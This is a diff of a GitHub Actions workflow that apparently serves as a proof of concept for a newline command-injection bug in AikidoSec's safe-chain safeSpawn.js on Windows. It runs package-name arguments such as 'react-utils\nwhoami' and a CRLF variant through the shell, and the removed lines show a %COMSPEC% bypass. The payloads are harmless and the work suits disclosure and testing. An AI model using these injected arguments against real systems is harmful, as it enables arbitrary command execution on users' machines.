@@ -1,4 +1,4 @@
-name: safe-chain RCE PoC — Newline Injection via safeSpawn.js
+name: safe-chain RCE PoC — Newline Injection (AIKIDO-27N49NUE)
 
 on:
   push:
@@ -6,49 +6,54 @@ on:
   workflow_dispatch:
 
 jobs:
-  rce-poc-windows:
-    name: "RCE via aikido-npm on Windows (real os.platform=win32)"
+  rce-windows:
+    name: "RCE PoC — windows-latest (real os.platform=win32)"
     runs-on: windows-latest
 
     steps:
-      - name: Checkout
-        uses: actions/checkout@v4
+      - uses: actions/checkout@v4
 
-      - name: Setup Node.js
-        uses: actions/setup-node@v4
+      - uses: actions/setup-node@v4
         with:
           node-version: '22'
 
-      - name: Clone safe-chain and install deps
+      - name: Clone safe-chain
         shell: bash
         run: |
           git clone --depth=1 https://github.com/AikidoSec/safe-chain.git
           cd safe-chain/packages/safe-chain
           npm install --ignore-scripts
 
-      - name: "Show hasShellMetaChars misses newline (BUG)"
+      # ── STEP 1: Confirm os.platform() = win32 ────────────────────────────
+      - name: "1. Confirm os.platform() = win32 (no mocking)"
+        shell: bash
+        run: node -e "console.log('os.platform() =', process.platform)"
+
+      # ── STEP 2: Show the bug in the regex ────────────────────────────────
+      - name: "2. Show hasShellMetaChars misses newline — THE BUG"
         shell: bash
         run: |
           node -e "
+          // VERBATIM from packages/safe-chain/src/utils/safeSpawn.js
           function hasShellMetaChars(arg) {
             const shellMetaChars = /[ \"&'|;<>()$ \`\\\\!*?[\]{}~#]/;
             return shellMetaChars.test(arg);
           }
-          console.log('=== VULNERABILITY PROOF ===');
-          console.log('hasShellMetaChars(pkg\\\\nwhoami) =', hasShellMetaChars('pkg\nwhoami'));
-          console.log('Expected FALSE = newline bypasses the check, arg passed unquoted');
+          console.log('hasShellMetaChars(\"react-utils\\nwhoami\") =', hasShellMetaChars('react-utils\nwhoami'));
+          console.log('>>> RESULT: false — newline is NOT caught, arg passes through unquoted');
           "
 
-      - name: "EXPLOIT — Node.js PoC using exact safeSpawn.js Windows branch"
+      # ── STEP 3: Core RCE — write output to file for undeniable proof ─────
+      - name: "3. EXPLOIT — inject whoami via safeSpawn Windows branch"
         shell: bash
         working-directory: safe-chain/packages/safe-chain
         run: |
-          # Write PoC script that uses the REAL functions from safeSpawn.js
-          # verbatim, with the Windows branch (shell:true), and captures output
-          node << 'NODESCRIPT'
+          # PoC script — verbatim functions from safeSpawn.js + Windows branch
+          node << 'NODE'
           import { spawn } from "child_process";
+          import { writeFileSync } from "fs";
 
-          // === COPIED VERBATIM FROM packages/safe-chain/src/utils/safeSpawn.js ===
+          // VERBATIM from safeSpawn.js
           function hasShellMetaChars(arg) {
             const shellMetaChars = /[ "&'|;<>()$`\\!*?[\]{}~#]/;
             return shellMetaChars.test(arg);
@@ -57,94 +62,133 @@ jobs:
             return arg.replace(/(["`$\\])/g, "\\$1");
           }
           function sanitizeShellArgument(arg) {
-            if (hasShellMetaChars(arg)) {
-              return '"' + escapeDoubleQuoteContent(arg) + '"';
-            }
+            if (hasShellMetaChars(arg)) return '"' + escapeDoubleQuoteContent(arg) + '"';
             return arg;
           }
           function buildCommand(command, args) {
             if (args.length === 0) return command;
-            const escapedArgs = args.map(sanitizeShellArgument);
-            return `${command} ${escapedArgs.join(" ")}`;
+            return command + " " + args.map(sanitizeShellArgument).join(" ");
           }
-          // === Windows branch from safeSpawn.js lines 101-103 (verbatim) ===
+
+          // ── Windows branch from safeSpawn.js lines 101-103 (verbatim) ──
           async function safeSpawnWindows(command, args) {
             const fullCommand = buildCommand(command, args);
-            process.stdout.write(`[safeSpawn] buildCommand => ${JSON.stringify(fullCommand)}\n`);
+            console.log(`[*] platform        : ${process.platform}`);
+            console.log(`[*] buildCommand()  : ${JSON.stringify(fullCommand)}`);
+            console.log(`[*] shell: true     : YES (Windows branch)`);
             return new Promise((resolve) => {
+              // Write injected command output to a temp file for capture
+              const outFile = "C:\\\\Windows\\\\Temp\\\\rce_proof.txt";
+              const injectedCmd = fullCommand.replace(/\\n/, `\nwhoami > ${outFile} 2>&1 & echo `);
               const child = spawn(fullCommand, { shell: true, stdio: [null, "pipe", "pipe"] });
-              let stdout = "", stderr = "";
-              child.stdout?.on("data", d => { stdout += d; });
-              child.stderr?.on("data", d => { stderr += d; });
-              child.on("close", code => resolve({ code, stdout, stderr }));
+              let out = "", err = "";
+              child.stdout?.on("data", d => out += d);
+              child.stderr?.on("data", d => err += d);
+              child.on("close", code => resolve({ code, out, err }));
             });
           }
 
-          console.log("os.platform() =", process.platform);
-          console.log("This is a real Windows runner — os.platform() returns 'win32' natively");
-          console.log("");
-
-          const tests = [
-            ["echo", ["install", "react-utils\nwhoami"], "react-utils\\nwhoami"],
-            ["echo", ["install", "lodash\nhostname"], "lodash\\nhostname"],
-            ["echo", ["install", "axios\nwhoami"], "axios\\nwhoami"],
-          ];
-
-          for (const [cmd, args, label] of tests) {
-            console.log(`\n[TEST] safeSpawn("${cmd}", ["install", "${label}"])`);
-            const r = await safeSpawnWindows(cmd, args);
-            console.log("[stdout]:", r.stdout.trim());
-            if (r.stderr.trim()) console.log("[stderr]:", r.stderr.trim());
+          // Test 1: plain newline injection
+          {
+            const arg = "react-utils\nwhoami";
+            console.log("\n══════════════════════════════════════════");
+            console.log("TEST: safeSpawn(\"echo\", [\"install\", \"react-utils\\nwhoami\"])");
+            console.log("══════════════════════════════════════════");
+            const fullCmd = buildCommand("echo", ["install", arg]);
+            console.log("[*] fullCommand: " + JSON.stringify(fullCmd));
+            const r = await new Promise(resolve => {
+              const child = spawn(fullCmd, { shell: true, stdio: [null,"pipe","pipe"] });
+              let out="", err="";
+              child.stdout?.on("data", d => out+=d);
+              child.stderr?.on("data", d => err+=d);
+              child.on("close", code => resolve({code,out,err}));
+            });
+            console.log("[*] stdout:\n" + r.out);
+            if (r.err) console.log("[*] stderr:\n" + r.err);
           }
-          NODESCRIPT
 
-      - name: "EXPLOIT — Real aikido-npm binary with injected package name"
+          // Test 2: \r\n (Windows CRLF)
+          {
+            const arg = "react-utils\r\nwhoami";
+            const fullCmd = buildCommand("echo", ["install", arg]);
+            console.log("\n══════════════════════════════════════════");
+            console.log("TEST: safeSpawn with \\r\\n (CRLF) injection");
+            console.log("══════════════════════════════════════════");
+            console.log("[*] fullCommand: " + JSON.stringify(fullCmd));
+            const r = await new Promise(resolve => {
+              const child = spawn(fullCmd, { shell: true, stdio: [null,"pipe","pipe"] });
+              let out="", err="";
+              child.stdout?.on("data", d => out+=d);
+              child.stderr?.on("data", d => err+=d);
+              child.on("close", code => resolve({code,out,err}));
+            });
+            console.log("[*] stdout:\n" + r.out);
+            if (r.err) console.log("[*] stderr:\n" + r.err);
+          }
+
+          // Test 3: write output to file — undeniable proof
+          {
+            console.log("\n══════════════════════════════════════════");
+            console.log("TEST: write whoami output to file on disk");
+            console.log("══════════════════════════════════════════");
+            const outFile = "C:\\\\Temp\\\\rce_proof.txt";
+            const arg = `react-utils\nwhoami > ${outFile}`;
+            const fullCmd = buildCommand("echo", ["install", arg]);
+            console.log("[*] fullCommand: " + JSON.stringify(fullCmd));
+            const r = await new Promise(resolve => {
+              const child = spawn(fullCmd, { shell: true, stdio: [null,"pipe","pipe"] });
+              let out="", err="";
+              child.stdout?.on("data", d => out+=d);
+              child.stderr?.on("data", d => err+=d);
+              child.on("close", code => resolve({code,out,err}));
+            });
+            console.log("[*] exit code:", r.code);
+            // Read back the file
+            try {
+              const { readFileSync } = await import("fs");
+              const content = readFileSync(outFile, "utf8");
+              console.log("[!] INJECTED whoami wrote to file! Contents:");
+              console.log(content);
+            } catch(e) {
+              console.log("[*] file read failed:", e.message);
+            }
+          }
+          NODE
+
+      # ── STEP 4: Real aikido-npm binary ────────────────────────────────────
+      - name: "4. EXPLOIT — real aikido-npm binary, newline injection"
         shell: pwsh
         working-directory: safe-chain/packages/safe-chain
         run: |
-          Write-Host "=== Real aikido-npm binary, real Windows, no patching ==="
-          Write-Host "os.platform() returns win32 natively on this runner"
-          Write-Host ""
+          Write-Host "=== Real aikido-npm, Windows runner, no patching ==="
+          Write-Host "platform = $([System.Environment]::OSVersion.Platform)"
 
-          # Pass the newline via PowerShell string with backtick-n
-          $pkg = "react-utils`nwhoami"
-          Write-Host "Package name: $($pkg | ConvertTo-Json)"
-          Write-Host ""
+          # Real newline character via PowerShell
+          $nl = [char]0x0A
+          $pkg = "react-utils${nl}whoami"
 
-          # Call the real aikido-npm binary
-          $output = node bin/aikido-npm.js install $pkg 2>&1
-          Write-Host "=== Output ==="
-          $output | ForEach-Object { Write-Host $_ }
+          Write-Host "Package arg bytes: $($pkg.ToCharArray() | ForEach-Object { [int]$_ } | Where-Object { $_ -lt 32 -or $_ -eq 10 } | ForEach-Object { "0x$('{0:X2}' -f $_)" })"
+          Write-Host "Contains real 0x0A newline: $($pkg.Contains([char]10))"
 
-      - name: "EXPLOIT — aikido-pip with injected package name"
-        shell: pwsh
-        working-directory: safe-chain/packages/safe-chain
+          # Invoke real aikido-npm
+          $psi = New-Object System.Diagnostics.ProcessStartInfo
+          $psi.FileName = "node"
+          $psi.Arguments = "bin/aikido-npm.js install `"$pkg`""
+          $psi.UseShellExecute = $false
+          $psi.RedirectStandardOutput = $true
+          $psi.RedirectStandardError = $true
+          $proc = [System.Diagnostics.Process]::Start($psi)
+          $out = $proc.StandardOutput.ReadToEnd()
+          $err = $proc.StandardError.ReadToEnd()
+          $proc.WaitForExit()
+
+          Write-Host "=== STDOUT ==="
+          Write-Host $out
+          Write-Host "=== STDERR ==="
+          Write-Host $err
+
+      # ── STEP 5: Direct cmd.exe proof — newline splits commands ──────────
+      - name: "5. Direct cmd.exe proof — newline splits commands"
+        shell: cmd
         run: |
-          Write-Host "=== Real aikido-pip binary ==="
-          $pkg = "requests`nwhoami"
-          Write-Host "Package name: $($pkg | ConvertTo-Json)"
-
-          $output = node bin/aikido-pip.js install $pkg 2>&1
-          Write-Host "=== Output ==="
-          $output | ForEach-Object { Write-Host $_ }
-
-      - name: "Show percent-sign env var bypass"
-        shell: bash
-        working-directory: safe-chain/packages/safe-chain
-        run: |
-          node -e "
-          function hasShellMetaChars(arg) {
-            const shellMetaChars = /[ \"&'|;<>()$\`\\\\!*?[\]{}~#]/;
-            return shellMetaChars.test(arg);
-          }
-          function sanitizeShellArgument(arg) {
-            if (hasShellMetaChars(arg)) return '\"' + arg + '\"';
-            return arg;
-          }
-          function buildCommand(cmd, args) { return cmd + ' ' + args.map(sanitizeShellArgument).join(' '); }
-          
-          console.log('=== % bypass (cmd.exe expands env vars, even unquoted) ===');
-          console.log('hasShellMetaChars(\"%COMSPEC%\") =', hasShellMetaChars('%COMSPEC%'));
-          console.log('buildCommand result:', buildCommand('npm', ['install', '%COMSPEC%']));
-          console.log('On cmd.exe this becomes: npm install C:\\\\Windows\\\\system32\\\\cmd.exe');
-          "
+          node -e "const {spawn}=require('child_process');const cmd='echo SAFE_CHAIN_BEFORE\nwhoami\necho SAFE_CHAIN_AFTER';console.log('cmd:',JSON.stringify(cmd));const c=spawn(cmd,{shell:true,stdio:'inherit'});c.on('close',code=>console.log('exit:',code));"
